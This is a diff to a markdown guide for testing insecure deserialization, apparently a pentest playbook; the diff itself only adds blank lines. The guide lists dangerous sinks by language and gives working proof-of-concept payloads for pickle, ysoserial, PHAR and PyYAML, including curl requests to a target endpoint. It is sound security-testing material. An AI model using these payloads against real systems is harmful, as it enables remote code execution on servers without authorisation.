@@ -21,6 +21,8 @@ ysoserial.net, marshalsec, phpggc) still make this a top-tier finding.
 ## 2. Dangerous sinks by language
 
 ### Python
+
+
 - `pickle.loads` / `pickle.load` / `pickle.Unpickler`
 - `dill.loads`, `cloudpickle.loads`, `shelve.open`
 - `yaml.load()` *without* `Loader=SafeLoader`
@@ -36,6 +38,8 @@ semgrep --config p/insecure-transport --config p/python /workspace/src -o /works
 ```
 
 ### Java
+
+
 - `ObjectInputStream.readObject`
 - `XMLDecoder.readObject`
 - `Jackson ObjectMapper` with default typing + polymorphic types
@@ -46,22 +50,30 @@ semgrep --config p/insecure-transport --config p/python /workspace/src -o /works
 Gadgets: ysoserial payloads (CommonsCollections, Spring, Groovy, C3P0)
 
 ### .NET
+
+
 - `BinaryFormatter.Deserialize` (deprecated but still common)
 - `SoapFormatter`, `LosFormatter`, `ObjectStateFormatter`
 - `JavaScriptSerializer` with `SimpleTypeResolver`
 - `Json.NET` with `TypeNameHandling != None`
 
 ### PHP
+
+
 - `unserialize()` on any user input
 - PHAR uploads — `file_exists("phar://upload.phar")` triggers deser
 - Laravel `decrypt()` → `unserialize` (pre-patched APP_KEY leak chain)
 
 ### Ruby
+
+
 - `Marshal.load`
 - `YAML.load` (before Psych 4 safe default)
 - `Oj.load` without `mode: :rails`
 
 ### Node.js
+
+
 - `node-serialize` `unserialize()`
 - `serialize-to-js` `deserialize()`
 - `vm.runInNewContext(userInput)` — not technically deser but same impact
@@ -98,21 +110,25 @@ jq '.dependencies | keys[]' /workspace/src/package.json | grep -E 'lodash|ejs|ha
 ## 5. PoC templates
 
 ### Python pickle (direct)
+
 ```python
 import pickle, base64, os
 class E:
     def __reduce__(self): return (os.system, ("id > /tmp/pwn",))
 print(base64.b64encode(pickle.dumps(E())).decode())
 ```
+
 Send as cookie/body; success = `/tmp/pwn` present or command output reflected.
 
 ### Java ysoserial
+
 ```bash
 java -jar ysoserial.jar CommonsCollections5 'touch /tmp/pwn' | base64 -w0
 curl -X POST https://target.com/api/import -H "Content-Type: application/x-java-serialized-object" --data-binary @payload.ser
 ```
 
 ### PHP PHAR
+
 ```bash
 php -d phar.readonly=0 build-phar.php
 curl -F 'file=@evil.phar' https://target.com/upload
@@ -120,6 +136,7 @@ curl -F 'file=@evil.phar' https://target.com/upload
 ```
 
 ### YAML (PyYAML < safe default)
+
 ```yaml
 !!python/object/new:subprocess.check_output [["id"]]
 ```
